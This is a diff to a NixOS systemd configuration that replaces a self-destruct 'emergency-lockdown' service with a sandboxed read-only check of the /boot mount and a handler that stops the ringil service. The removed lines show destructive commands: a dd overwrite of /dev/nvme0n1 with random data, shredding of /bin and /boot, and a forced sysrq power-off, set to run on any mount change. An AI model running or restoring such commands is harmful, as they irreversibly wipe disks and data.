@@ -17,29 +17,33 @@ in {
 
   boot.kernel.sysctl."kernel.yama.ptrace_scope" = lib.mkDefault 1;
 
-  systemd.paths.monitor-boot-rw = {
-    description = "Monitors the mount status of /boot";
-    pathConfig.Unit = "emergency-lockdown.service";
-    pathConfig.PathChanged = "/proc/self/mounts";
-    wantedBy = ["multi-user.target"];
+  systemd.timers.check-boot = lib.mkIf isProd {
+    wantedBy = ["timers.target"];
+    timerConfig = {
+      OnBootSec = "30s";
+      OnUnitActiveSec = "30s";
+      AccuracySec = "1s";
+    };
   };
 
-  systemd.services.emergency-lockdown = {
-    description = "Ringil neutralization in case of intrusion.";
-
-    path = with pkgs; [srm coreutils utillinux kbd];
-
-    script = ''
-      dd if=/dev/urandom of=/dev/nvme0n1 bs=512 count=32768 conv=fsync
-      find /bin /boot -type f -exec shred -u {} +
-      clear > /dev/tty1
-      echo 1 > /proc/sys/kernel/sysrq
-      echo o > /proc/sysrq-trigger
-    '';
-
+  systemd.services.check-boot = lib.mkIf isProd {
+    description = "Verify the production EFI mount without modifying it";
+    unitConfig.OnFailure = "isolate-analytics.service";
     serviceConfig = {
       Type = "oneshot";
-      OOMScoreAdjust = -1000;
+      User = "nobody";
+      NoNewPrivileges = true;
+      CapabilityBoundingSet = "";
+      ExecStart = "${pkgs.util-linux}/bin/findmnt --kernel --noheadings --mountpoint /boot --options ro --output TARGET";
+    };
+  };
+
+  systemd.services.isolate-analytics = lib.mkIf isProd {
+    description = "Stop analytics after EFI mount policy failure";
+    serviceConfig = {
+      Type = "oneshot";
+      NoNewPrivileges = true;
+      ExecStart = "/run/current-system/sw/bin/systemctl stop ringil.service";
     };
   };
 }
